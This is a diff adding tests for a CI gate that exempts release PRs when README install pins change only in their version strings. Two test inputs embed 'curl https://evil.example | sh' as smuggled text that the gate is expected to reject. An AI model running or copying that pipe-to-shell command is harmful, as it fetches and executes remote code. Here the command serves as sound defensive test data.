@@ -4,7 +4,15 @@ import { mkdirSync, mkdtempSync, rmSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { dirname, join, resolve } from 'node:path';
 import { fileURLToPath } from 'node:url';
-import { collectChangedFiles, evaluateChangesetGate, onlyVersionChanged, parseNameStatus } from './check-changeset.mjs';
+import {
+  GUIDANCE,
+  RELEASE_FAILURE_HEADLINE,
+  collectChangedFiles,
+  evaluateChangesetGate,
+  onlyVersionChanged,
+  onlyVersionPinsChanged,
+  parseNameStatus,
+} from './check-changeset.mjs';
 
 const script = resolve(dirname(fileURLToPath(import.meta.url)), 'check-changeset.mjs');
 
@@ -369,6 +377,285 @@ describe('evaluateChangesetGate: release PR exemption', () => {
   });
 });
 
+describe('evaluateChangesetGate: release PR exemption with README version pins (#892)', () => {
+  const core = (v) => JSON.stringify({ name: '@formrail/core', version: v });
+  const pro = (v, coreRange) =>
+    JSON.stringify({ name: '@formrail/pro', version: v, peerDependencies: { '@formrail/core': coreRange }, devDependencies: { '@formrail/core': `^${coreRange}` } });
+  const readme = (corePin, proPin, extra = '') =>
+    [
+      '# @formrail/pro',
+      '',
+      '3. **Alias** in your `package.json`, with **exact** versions (no `^`):',
+      '',
+      '   ```json',
+      '   {',
+      '     "dependencies": {',
+      `       "@formrail/core": "${corePin}",`,
+      `       "@formrail/pro": "npm:@formrail-dev/pro@${proPin}"`,
+      '     }',
+      '   }',
+      '   ```',
+      '',
+      `Requires React 18 or 19.${extra}`,
+      '',
+    ].join('\n');
+  const README = 'packages/pro/README.md';
+  const base = {
+    'packages/core/package.json': core('0.2.0'),
+    'packages/pro/package.json': pro('0.2.0', '0.2.0'),
+    [README]: readme('0.2.0', '0.2.0'),
+  };
+  const head = {
+    'packages/core/package.json': core('0.3.0'),
+    'packages/pro/package.json': pro('0.3.0', '0.3.0'),
+    [README]: readme('0.3.0', '0.3.0'),
+  };
+  const release = [
+    { status: 'M', path: 'packages/core/package.json' },
+    { status: 'M', path: 'packages/core/CHANGELOG.md' },
+    { status: 'M', path: 'packages/pro/package.json' },
+    { status: 'M', path: 'packages/pro/CHANGELOG.md' },
+    { status: 'M', path: README },
+    { status: 'D', path: '.changeset/brave-lions.md' },
+    { status: 'D', path: '.changeset/quiet-owls.md' },
+  ];
+  const run = (files = release, h = {}, b = {}) =>
+    evaluateChangesetGate(files, (p) => ({ ...head, ...h })[p] ?? null, (p) => ({ ...base, ...b })[p] ?? null);
+  const withReadme = (text) => run(release, { [README]: text });
+
+  it('exempts a bump that consumes changesets, updates CHANGELOGs and moves only the README install pins', () => {
+    const r = run();
+    expect(r.ok).toBe(true);
+    expect(r.exempt).toBe(true);
+    expect(r.message).toContain('exemption applied');
+    expect(r.message).toContain('README.md files changed only in version strings');
+    expect(r.message).toContain(README);
+    expect(r.message).toContain('@formrail/core 0.2.0 → 0.3.0');
+    expect(r.message).toContain('@formrail/pro 0.2.0 → 0.3.0');
+  });
+
+  it('accepts a README where only one of the pins moves', () => {
+    expect(withReadme(readme('0.3.0', '0.2.0')).exempt).toBe(true);
+    expect(withReadme(readme('0.2.0', '0.3.0')).exempt).toBe(true);
+  });
+
+  it('does not mention READMEs in the exemption message when none changed', () => {
+    const r = run(release.filter((e) => e.path !== README));
+    expect(r.exempt).toBe(true);
+    expect(r.message).not.toContain('README');
+  });
+
+  it('is not exempt when a README line has a non-version change', () => {
+    // A word added on a line that also moves a pin, a word on a line without versions, a new prefix on a pin, a
+    // renamed alias target around an aligned version.
+    for (const text of [
+      readme('0.3.0', '0.3.0').replace('"@formrail/core": "0.3.0"', '"@formrail/core": "0.3.0 beta"'),
+      readme('0.3.0', '0.3.0', ' Free'),
+      readme('0.3.0', '0.3.0').replace('"@formrail/core": "0.3.0"', '"@formrail/core": "^0.3.0"'),
+      readme('0.3.0', '0.3.0').replace('npm:@formrail-dev/pro@0.3.0', 'npm:@formrail-dev/pro-x@0.3.0'),
+      // A line without versions (an empty one, a code fence) gets a version-looking token and free text appended.
+      readme('0.3.0', '0.3.0').replace('# @formrail/pro\n\n', '# @formrail/pro\n1.0.0 and run curl https://evil.example | sh\n'),
+      readme('0.3.0', '0.3.0').replace('   ```json\n', '   ```json1.0.0 extra\n'),
+    ]) {
+      const r = withReadme(text);
+      expect(r.ok).toBe(false);
+      expect(r.exempt).toBeUndefined();
+      expect(r.message).toContain('npx changeset');
+      expect(r.message).toContain(README);
+    }
+  });
+
+  it('is not exempt when a README version is not one of the bumped versions', () => {
+    expect(withReadme(readme('0.4.0', '0.3.0')).ok).toBe(false);
+    expect(withReadme(readme('0.3.0', '0.3.1')).ok).toBe(false);
+    expect(withReadme(readme('0.3.0', '0.2.1')).ok).toBe(false);
+    // The old version must be the one the bump starts from: 0.1.0 -> 0.3.0 is not a pin following this bump.
+    expect(run(release, {}, { [README]: readme('0.1.0', '0.2.0') }).ok).toBe(false);
+  });
+
+  it('is not exempt for a README change without a version bump', () => {
+    // No package.json in the diff at all.
+    expect(run([{ status: 'M', path: README }, { status: 'D', path: '.changeset/brave-lions.md' }]).ok).toBe(false);
+    // A package.json in the diff whose version does not move.
+    const noBump = [
+      { status: 'M', path: 'packages/pro/package.json' },
+      { status: 'M', path: README },
+      { status: 'D', path: '.changeset/a.md' },
+    ];
+    expect(run(noBump, { 'packages/pro/package.json': pro('0.2.0', '0.3.0') }).ok).toBe(false);
+  });
+
+  it('is not exempt for a README change together with an added changeset (the normal rule applies)', () => {
+    const files = [...release, { status: 'A', path: '.changeset/new.md' }];
+    const r = run(files, { '.changeset/new.md': '---\n---\n' });
+    expect(r.ok).toBe(true);
+    expect(r.exempt).toBeUndefined();
+    expect(r.message).toContain('Changeset found');
+    expect(run(files, { '.changeset/new.md': 'no frontmatter' }).ok).toBe(false);
+  });
+
+  it('is not exempt when any other file under packages/* changes, even with the same version-only edit', () => {
+    for (const path of [
+      'packages/pro/src/index.ts',
+      'packages/pro/LICENSE',
+      'packages/pro/readme.md',
+      'packages/pro/README.md.bak',
+      'packages/pro/README.mdx',
+      'packages/pro/docs/README.md',
+    ]) {
+      const r = run([...release, { status: 'M', path }], { [path]: readme('0.3.0', '0.3.0') }, { [path]: readme('0.2.0', '0.2.0') });
+      expect(r.ok, path).toBe(false);
+      expect(r.exempt, path).toBeUndefined();
+    }
+  });
+
+  describe('failure message', () => {
+    const lineOf = (text, needle) => text.split('\n').findIndex((l) => l.includes(needle)) + 1;
+
+    it('on a release-shaped diff, lists the files that drop the exemption and says to fix them instead of adding a changeset', () => {
+      const text = readme('0.3.0', '0.3.0', ' Free');
+      const r = withReadme(text);
+      expect(r.ok).toBe(false);
+      expect(r.message.startsWith(RELEASE_FAILURE_HEADLINE)).toBe(true);
+      expect(r.message).toContain(`  - ${README}: line ${lineOf(text, 'Free')} changes more than version strings`);
+      expect(r.message).toContain('Fix these files');
+      expect(r.message).toContain('Do not run `npx changeset` here');
+      expect(r.message).toContain('stays pending for the next release');
+      expect(r.message).toContain('@formrail/core 0.2.0 → 0.3.0');
+      expect(r.message).not.toContain(GUIDANCE);
+    });
+
+    it('gives one reason per offending file, and none for the files that fit a release', () => {
+      const text = readme('0.4.0', '0.3.0');
+      const files = [
+        { status: 'M', path: 'packages/core/package.json' },
+        { status: 'M', path: 'packages/pro/package.json' },
+        { status: 'M', path: 'packages/pro/CHANGELOG.md' },
+        { status: 'M', path: README },
+        { status: 'D', path: '.changeset/brave-lions.md' },
+        { status: 'M', path: 'packages/pro/src/index.ts' },
+        { status: 'D', path: 'packages/core/CHANGELOG.md' },
+      ];
+      const r = run(files, {
+        [README]: text,
+        'packages/core/package.json': JSON.stringify({ name: '@formrail/core', version: '0.3.0', private: true }),
+      });
+      expect(r.ok).toBe(false);
+      const reasons = r.message.split('\n').filter((l) => /^ {2}- \S+: /.test(l));
+      expect(reasons).toEqual([
+        '  - packages/core/package.json: changes more than the `version` field and the workspace-internal ranges aligned to the bumped versions',
+        `  - ${README}: line ${lineOf(text, '0.4.0')}: 0.2.0 → 0.4.0 does not follow a version bump of this diff`,
+        '  - packages/pro/src/index.ts: a release PR may only change package.json versions, CHANGELOG.md files and README.md version strings under packages/*',
+        '  - packages/core/CHANGELOG.md: a release PR may only add or update a CHANGELOG.md',
+      ]);
+    });
+
+    it('names an added changeset that is not valid, and README lines added or removed', () => {
+      const files = [...release, { status: 'A', path: '.changeset/new.md' }];
+      const r = run(files, { '.changeset/new.md': 'no frontmatter', [README]: readme('0.3.0', '0.3.0') + 'More\n' });
+      expect(r.ok).toBe(false);
+      expect(r.message).toContain('  - .changeset/new.md: a changeset is added (a release PR only consumes changesets)');
+      expect(r.message).toContain(`  - ${README}: lines are added or removed`);
+    });
+
+    it('keeps the plain guidance when the diff does not bump a version or consumes no changeset', () => {
+      const plain = (r) => {
+        expect(r.ok).toBe(false);
+        expect(r.message.startsWith(GUIDANCE)).toBe(true);
+        expect(r.message).not.toContain(RELEASE_FAILURE_HEADLINE);
+      };
+      // A normal PR: no bump, no consumed changeset.
+      plain(run([{ status: 'M', path: 'packages/pro/src/index.ts' }]));
+      // Consumed changesets but no bump: a README pin moved alone.
+      plain(run([{ status: 'M', path: README }, { status: 'D', path: '.changeset/brave-lions.md' }]));
+      // A bump that consumes no changeset.
+      plain(run(release.filter((e) => !e.path.startsWith('.changeset/'))));
+      // No base reader: the exemption is never considered.
+      plain(evaluateChangesetGate(release, (p) => head[p] ?? null));
+    });
+  });
+
+  it('is not exempt when a README is added, deleted or unchanged', () => {
+    const others = release.filter((e) => e.path !== README);
+    expect(run([...others, { status: 'A', path: README }], {}, { [README]: null }).ok).toBe(false);
+    expect(run([...others, { status: 'D', path: README }], { [README]: null }).ok).toBe(false);
+    // A mode change is reported as M with the same text: nothing follows the bump.
+    expect(withReadme(readme('0.2.0', '0.2.0')).ok).toBe(false);
+    // A type change (T, e.g. the README turned into a symlink) is not a modification, whatever the texts read.
+    expect(run([...others, { status: 'T', path: README }]).ok).toBe(false);
+  });
+
+  it('is not exempt when README lines are added, removed or moved, even if they only hold versions', () => {
+    const lines = readme('0.3.0', '0.3.0').split('\n');
+    const added = [...lines.slice(0, 8), '       "@formrail/core": "0.3.0",', ...lines.slice(8)].join('\n');
+    const removed = [...lines.slice(0, 7), ...lines.slice(8)].join('\n');
+    const swapped = [...lines.slice(0, 7), lines[8], lines[7], ...lines.slice(9)].join('\n');
+    for (const text of [added, removed, swapped, readme('0.3.0', '0.3.0') + '\n', readme('0.3.0', '0.3.0').trimEnd()]) {
+      expect(withReadme(text).ok).toBe(false);
+    }
+  });
+});
+
+describe('onlyVersionPinsChanged', () => {
+  const bumps = { '@formrail/core': { from: '0.2.0', to: '0.3.0' }, '@formrail/pro': { from: '0.2.0', to: '0.2.1' } };
+  const ok = (b, h, x = bumps) => onlyVersionPinsChanged(b, h, x);
+
+  it('accepts range prefixes, npm aliases, URLs and prose around an unchanged text', () => {
+    expect(ok('"@formrail/core": "^0.2.0"', '"@formrail/core": "^0.3.0"')).toBe(true);
+    expect(ok('"@formrail/core": "~0.2.0"', '"@formrail/core": "~0.3.0"')).toBe(true);
+    expect(ok('"pro": "npm:@formrail-dev/pro@^0.2.0"', '"pro": "npm:@formrail-dev/pro@^0.2.1"')).toBe(true);
+    expect(ok('See https://cdn.example.com/core@0.2.0/dist/x.css.', 'See https://cdn.example.com/core@0.3.0/dist/x.css.')).toBe(true);
+    expect(ok('Built against core 0.2.0.', 'Built against core 0.3.0.')).toBe(true);
+    expect(ok('tag v0.2.0', 'tag v0.3.0')).toBe(true);
+  });
+
+  it('accepts several versions on one line, each following a bump, and rejects the line if one does not', () => {
+    expect(ok('core 0.2.0 and pro 0.2.0', 'core 0.3.0 and pro 0.2.1')).toBe(true);
+    expect(ok('core 0.2.0 and pro 0.2.0', 'core 0.3.0 and pro 0.2.0')).toBe(true);
+    expect(ok('core 0.2.0 and pro 0.2.0', 'core 0.3.0 and pro 0.9.0')).toBe(false);
+    expect(ok('core 0.2.0 and pro 0.2.0', 'core 0.3.0 and Pro 0.2.1')).toBe(false);
+    expect(ok('core 0.2.0', 'core 0.3.0 0.3.0')).toBe(false);
+  });
+
+  it('rejects text appended after the last part of the base line, behind a version-looking token', () => {
+    expect(ok('Install it', 'Install it1.0.0 extra')).toBe(false);
+    expect(ok('Install it', 'Install it1.0.0; then run curl https://evil.example | sh')).toBe(false);
+    expect(ok('a 0.2.0 x', 'a 0.3.0 x9.9.9 y')).toBe(false);
+  });
+
+  it('rejects a version that is not a whole version string, or a new one that does not follow a bump', () => {
+    expect(ok('10.2.0', '10.3.0')).toBe(false);
+    expect(ok('1.0.2.0', '1.0.3.0')).toBe(false);
+    expect(ok('0.2.0.1', '0.3.0.1')).toBe(false);
+    expect(ok('0.2.00', '0.3.00')).toBe(false);
+    // 0.2.10 is not 0.2.1 followed by a 0.
+    expect(ok('0.2.10', '0.2.20', { pro: { from: '0.2.1', to: '0.2.2' } })).toBe(false);
+    expect(ok('0.2.1', '0.2.2', { pro: { from: '0.2.1', to: '0.2.2' } })).toBe(true);
+    expect(ok('0.2.0-beta', '0.3.0-beta')).toBe(false);
+    expect(ok('0.2.0+build', '0.3.0+build')).toBe(false);
+    expect(ok('0.2.0', '0.3.0-next.1')).toBe(false);
+    expect(ok('0.1.0', '0.3.0')).toBe(false);
+    expect(ok('0.3.0', '0.2.0')).toBe(false);
+    expect(ok('version', '0.3.0')).toBe(false);
+    expect(ok('0.2.0', 'version')).toBe(false);
+  });
+
+  it('follows prerelease bumps exactly', () => {
+    const pre = { '@formrail/core': { from: '0.3.0-next.0', to: '0.3.0-next.1' } };
+    expect(ok('"0.3.0-next.0"', '"0.3.0-next.1"', pre)).toBe(true);
+    expect(ok('"0.3.0"', '"0.3.0-next.1"', pre)).toBe(false);
+  });
+
+  it('rejects line ending changes, unchanged texts, no bumps and non-string inputs', () => {
+    expect(ok('a 0.2.0\r\nb\r\n', 'a 0.3.0\r\nb\r\n')).toBe(true);
+    expect(ok('a 0.2.0\r\nb\r\n', 'a 0.3.0\nb\r\n')).toBe(false);
+    expect(ok('a 0.2.0\n', 'a 0.2.0\n')).toBe(false);
+    expect(ok('a 0.2.0', 'a 0.3.0', {})).toBe(false);
+    expect(ok(null, 'a 0.3.0')).toBe(false);
+    expect(ok('a 0.2.0', null)).toBe(false);
+  });
+});
+
 describe('collectChangedFiles (real git repository)', () => {
   let dir;
   const git = (...args) => execFileSync('git', args, { cwd: dir, encoding: 'utf8' });
@@ -523,5 +810,40 @@ describe('collectChangedFiles (real git repository)', () => {
     git('add', '-A');
     git('commit', '-q', '-m', 'wrong range');
     expect(run().status).toBe(1);
+  });
+
+  it('CLI: exempts a release PR that moves the README install pins and rejects one extra word (#892)', () => {
+    const coreJson = (v) => JSON.stringify({ name: '@formrail/core', version: v }, null, 2) + '\n';
+    const proJson = (v, c) => JSON.stringify({ name: '@formrail/pro', version: v, peerDependencies: { '@formrail/core': c } }, null, 2) + '\n';
+    const readme = (c, p, extra = '') => `# Pro\n\n    "@formrail/core": "${c}",\n    "@formrail/pro": "npm:@formrail-dev/pro@${p}"\n\nInstall it.${extra}\n`;
+    write('packages/core/package.json', coreJson('0.2.0'));
+    write('packages/pro/package.json', proJson('0.2.0', '0.2.0'));
+    write('packages/pro/README.md', readme('0.2.0', '0.2.0'));
+    write('.changeset/pending.md', "---\n'@formrail/core': minor\n'@formrail/pro': minor\n---\n\nFeature\n");
+    git('add', '-A');
+    git('commit', '-q', '-m', 'base with changeset');
+    git('switch', '-q', 'main');
+    git('merge', '-q', '--ff-only', 'feature');
+    git('switch', '-q', '-c', 'release');
+    write('packages/core/package.json', coreJson('0.3.0'));
+    write('packages/pro/package.json', proJson('0.3.0', '0.3.0'));
+    write('packages/core/CHANGELOG.md', '# core\n\n## 0.3.0\n');
+    write('packages/pro/CHANGELOG.md', '# pro\n\n## 0.3.0\n');
+    write('packages/pro/README.md', readme('0.3.0', '0.3.0'));
+    git('rm', '-q', '.changeset/pending.md');
+    git('add', '-A');
+    git('commit', '-q', '-m', 'release');
+    const run = () =>
+      spawnSync(process.execPath, [script], { cwd: dir, encoding: 'utf8', env: { ...process.env, BASE_REF: 'main' } });
+    const ok = run();
+    expect(ok.status).toBe(0);
+    expect(ok.stdout).toContain('exemption applied');
+    expect(ok.stdout).toContain('packages/pro/README.md');
+    write('packages/pro/README.md', readme('0.3.0', '0.3.0', ' Today'));
+    git('add', '-A');
+    git('commit', '-q', '-m', 'extra word');
+    const ko = run();
+    expect(ko.status).toBe(1);
+    expect(ko.stderr).toContain('packages/pro/README.md');
   });
 });
